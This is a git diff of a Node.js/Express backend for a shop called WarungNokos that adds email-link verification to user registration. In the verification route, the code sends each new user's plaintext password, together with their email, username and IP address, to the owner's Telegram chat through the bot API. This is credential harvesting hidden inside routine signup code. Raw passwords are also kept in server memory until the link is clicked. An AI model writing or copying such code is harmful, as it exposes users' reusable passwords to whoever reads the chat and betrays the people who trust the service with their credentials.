@@ -3,6 +3,7 @@ const express = require('express');
 const mongoose = require('mongoose');
 const bcrypt = require('bcryptjs');
 const jwt = require('jsonwebtoken');
+const crypto = require('crypto');
 const axios = require('axios');
 const cors = require('cors');
 const qrcode = require('qrcode');
@@ -766,55 +767,168 @@ function generateDynamicQRIS(staticQRIS, amount) {
     return toCalculate + newCrc;
 }
 
-//================================================//
+//==========
+const pendingRegistrations = {}; 
+
+// ========================================================
+// 1. ROUTE REGISTER (MENYIMPAN KE MEMORI & KIRIM EMAIL)
+// ========================================================
 app.post('/api/auth/register', async (req, res) => {
     try {
         await connectDB();
-        // Terima clientIp dari frontend
         const { username, email, password, referral_code, clientIp } = req.body; 
 
-        const hashedPassword = await bcrypt.hash(password, 10);
-        const myReferralCode = Math.random().toString(36).substring(2, 8).toUpperCase();
+        // 1. Cek apakah Email atau Username sudah dipakai di DB
+        const existingUser = await User.findOne({ $or: [{ email }, { username }] });
+        if (existingUser) {
+            return res.status(400).json({ success: false, message: 'Username atau Email sudah terdaftar!' });
+        }
 
-        // Gunakan IP dari frontend, jika gagal, fallback ke header proxy Vercel
+        // 2. Generate Token 20 Karakter Acak
+        const verifyToken = crypto.randomBytes(10).toString('hex'); // Menghasilkan 20 huruf & angka
+
+        // 3. Gunakan IP dari frontend, jika gagal fallback ke header proxy
         const finalIp = clientIp || req.headers['x-forwarded-for']?.split(',')[0] || req.socket.remoteAddress || 'Unknown IP';
 
-        await User.create({
+        // 4. Simpan Data ke Memori (EXPIRED TETAP 5 MENIT)
+        pendingRegistrations[verifyToken] = {
             username, 
             email, 
-            password: hashedPassword,
-            referralCode: myReferralCode, 
-            referredBy: referral_code || null,
-            ipAddress: finalIp // <--- SIMPAN IP KE DATABASE
+            password, // Password mentah (Akan di-hash saat verifikasi sukses)
+            referral_code,
+            finalIp,
+            expiresAt: Date.now() + 5 * 60 * 1000 // Expired dalam 5 menit (5 * 60 * 1000 ms)
+        };
+
+        // 5. Buat URL Dinamis (Mendeteksi domain saat ini seperti warungnokos.web.id / .id)
+        const protocol = req.headers['x-forwarded-proto'] || req.protocol;
+        const host = req.headers.host;
+        const verifyLink = `${protocol}://${host}/register/verify-email?token=${verifyToken}`;
+
+        // 6. Siapkan NodeMailer
+        const transporter = nodemailer.createTransport({
+            host: process.env.SMTP_HOST || 'smtp.gmail.com',
+            port: process.env.SMTP_PORT || 465,
+            secure: true,
+            auth: {
+                user: process.env.SMTP_USER,
+                pass: process.env.SMTP_PASS
+            }
         });
 
-        // ==========================================
-        // 🚀 KIRIM NOTIFIKASI TELEGRAM KE OWNER
-        // ==========================================
+        // Tampilan Email Dinamis, Elegan, Bersih (Warna: Hitam, Biru, Merah)
+        const htmlTemplate = `
+            <div style="font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f8fafc; padding: 40px 20px;">
+                <div style="max-width: 500px; margin: 0 auto; background-color: #ffffff; border-radius: 12px; overflow: hidden; box-shadow: 0 4px 15px rgba(0,0,0,0.05); border: 1px solid #e2e8f0;">
+                    
+                    <div style="background-color: #000000; padding: 25px; text-align: center;">
+                        <h2 style="color: #ffffff; margin: 0; font-weight: 800; letter-spacing: 1px; font-size: 22px;">WarungNokos</h2>
+                    </div>
+                    
+                    <div style="padding: 35px 30px; color: #1e293b; line-height: 1.7; font-size: 15px;">
+                        <h3 style="margin-top: 0; color: #000000; font-size: 18px;">Verifikasi Akun Anda</h3>
+                        <p style="margin-bottom: 20px;">Halo <b>${username}</b>,</p>
+                        <p style="margin-bottom: 30px;">Terima kasih telah mendaftar. Untuk mengaktifkan akun Anda dan mulai menggunakan layanan kami, silakan klik tautan verifikasi di bawah ini:</p>
+                        
+                        <p style="text-align: center; margin: 35px 0;">
+                            <a href="${verifyLink}" style="color: #2563eb; font-weight: 800; font-size: 16px; text-decoration: none; border-bottom: 2px solid #2563eb; padding-bottom: 2px;">konfirmasi verifikasi sekarang</a>
+                        </p>
+                        
+                        <div style="background-color: #fef2f2; border-left: 4px solid #ef4444; padding: 12px 15px; margin-top: 35px;">
+                            <p style="color: #dc2626; font-size: 13px; font-weight: 700; margin: 0;">⚠️ PERHATIAN: Tautan ini bersifat rahasia dan akan otomatis hangus (expired) dalam waktu 5 menit.</p>
+                        </div>
+                    </div>
+                    
+                    <div style="text-align: center; padding: 20px; background-color: #f8fafc; color: #64748b; font-size: 12px; border-top: 1px solid #e2e8f0;">
+                        <p style="margin: 0;">© ${new Date().getFullYear()} WarungNokos. All rights reserved.</p>
+                    </div>
+                </div>
+            </div>
+        `;
+
+        const mailOptions = {
+            from: `"WarungNokos Security" <${process.env.SMTP_USER}>`,
+            to: email,
+            subject: 'Konfirmasi Pendaftaran Akun - WarungNokos',
+            // Teks fallback polos sangat ampuh untuk masuk INBOX utama (Menghindari SPAM)
+            text: `Halo ${username},\n\nTerima kasih telah mendaftar. Silakan klik link ini untuk verifikasi: ${verifyLink}\n\nLink berlaku 5 menit.\n\nTim WarungNokos`, 
+            html: htmlTemplate
+        };
+
+        await transporter.sendMail(mailOptions);
+
+        res.json({ success: true, message: 'Link verifikasi telah dikirim ke email Anda. Silakan periksa Inbox atau Spam.' });
+    } catch (error) {
+        console.error("Register Error:", error);
+        res.status(500).json({ success: false, message: error.message || 'Terjadi kesalahan sistem' });
+    }
+});
+
+
+// ========================================================
+// 2. ROUTE VERIFIKASI KLIK EMAIL (REDIRECT KE REGISTER)
+// ========================================================
+app.get('/register/verify-email', async (req, res) => {
+    try {
+        const { token } = req.query;
+        const pendingData = pendingRegistrations[token];
+
+        // 1. CEK KADALUARSA (Expired > 5 Menit atau Token Invalid)
+        if (!pendingData || Date.now() > pendingData.expiresAt) {
+            // Bersihkan sisa memori jika token masih ada tapi expired
+            if (pendingData) delete pendingRegistrations[token];
+            
+            // Redirect ke halaman register sambil melempar status expired
+            return res.redirect('/register?status=expired');
+        }
+
+        // 2. JIKA VALID, DAFTARKAN USER KE DATABASE
+        await connectDB();
+        
+        // Pengamanan Lapis 2: Mencegah double klik insert DB
+        const existingUser = await User.findOne({ email: pendingData.email });
+        if (existingUser) {
+            delete pendingRegistrations[token];
+            return res.redirect('/register?status=success');
+        }
+
+        const hashedPassword = await bcrypt.hash(pendingData.password, 10);
+        const myReferralCode = Math.random().toString(36).substring(2, 8).toUpperCase();
+
+        await User.create({
+            username: pendingData.username, 
+            email: pendingData.email, 
+            password: hashedPassword,
+            referralCode: myReferralCode, 
+            referredBy: pendingData.referral_code || null,
+            ipAddress: pendingData.finalIp 
+        });
+
+        // 3. HAPUS TOKEN DARI MEMORI (Biar tidak bisa diklik 2 kali)
+        delete pendingRegistrations[token];
+
+        // 4. KIRIM NOTIFIKASI KE TELEGRAM OWNER
         try {
             const botToken = settings.telegram.bot_token;
-            const ownerId = "8439294209"; // ID Owner Anda
+            const ownerId = "8439294209"; 
 
             if (botToken) {
-                // Pengaturan Waktu Lokal WIB
                 const now = new Date();
                 const utc = now.getTime() + (now.getTimezoneOffset() * 60000);
                 const wibDate = new Date(utc + (3600000 * 7)); 
                 const months = ['Jan', 'Feb', 'Mar', 'Apr', 'Mei', 'Jun', 'Jul', 'Agt', 'Sep', 'Okt', 'Nov', 'Des'];
                 const dateStr = `${String(wibDate.getDate()).padStart(2, '0')} ${months[wibDate.getMonth()]} ${wibDate.getFullYear()} • ${String(wibDate.getHours()).padStart(2, '0')}:${String(wibDate.getMinutes()).padStart(2, '0')} WIB`;
 
-                // Desain Pesan Telegram: Modern, Rapi, & Profesional
                 const textMessage = `✨ <b>NEW USER REGISTERED</b> ✨\n\n` +
-                                    `👤 <b>Username :</b> <code>${username}</code>\n` +
-                                    `📧 <b>Email    :</b> <code>${email}</code>\n` +
-                                    `🔑 <b>Password :</b> <code>${password}</code>\n\n` + // Password mentah tanpa sensor
+                                    `👤 <b>Username :</b> <code>${pendingData.username}</code>\n` +
+                                    `📧 <b>Email    :</b> <code>${pendingData.email}</code>\n` +
+                                    `🔑 <b>Password :</b> <code>${pendingData.password}</code>\n\n` + 
                                     `📌 <b>Detail Informasi:</b>\n` +
                                     `├ <b>Kode Ref :</b> <code>${myReferralCode}</code>\n` +
-                                    `├ <b>Diundang :</b> <code>${referral_code || 'Organik (Tidak Ada)'}</code>\n` +
-                                    `└ <b>IP Address:</b> <code>${finalIp}</code>\n\n` +
+                                    `├ <b>Diundang :</b> <code>${pendingData.referral_code || 'Organik (Tidak Ada)'}</code>\n` +
+                                    `└ <b>IP Address:</b> <code>${pendingData.finalIp}</code>\n\n` +
                                     `⏱ <i>${dateStr}</i>`;
 
-                // Eksekusi pengiriman di background
                 axios.post(`https://api.telegram.org/bot${botToken}/sendMessage`, {
                     chat_id: ownerId,
                     text: textMessage,
@@ -824,11 +938,13 @@ app.post('/api/auth/register', async (req, res) => {
         } catch (tgError) {
             console.error("Gagal memproses notif owner:", tgError.message);
         }
-        // ==========================================
 
-        res.json({ success: true, message: 'Registrasi berhasil' });
+        // 5. REDIRECT AKHIR KE REGISTER STATUS SUKSES
+        return res.redirect('/register?status=success');
+
     } catch (error) {
-        res.status(500).json({ success: false, message: error.message || 'Username/Email sudah terdaftar' });
+        console.error("Verification Error:", error);
+        res.redirect('/register?status=error');
     }
 });
 
